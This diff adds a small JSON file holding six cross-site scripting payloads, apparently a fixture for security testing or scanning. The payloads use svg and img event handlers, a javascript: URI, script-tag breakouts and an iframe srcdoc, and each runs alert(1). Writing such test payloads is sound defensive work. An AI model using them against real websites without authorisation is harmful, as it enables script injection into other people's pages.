@@ -1,0 +1,7 @@
+{"payloads":[
+ {"id":"P1","body":"<svg onload=alert(1)>"},
+ {"id":"P2","body":"<img src=x onerror=alert(1)>"},
+ {"id":"P3","body":"javascript:alert(1)"},
+ {"id":"P4","body":"\"><script>alert(1)</script>"},
+ {"id":"P5","body":"</script><script>alert(1)</script>"},
+ {"id":"P6","body":"<iframe srcdoc=<script>alert(1)</script>>"}]}
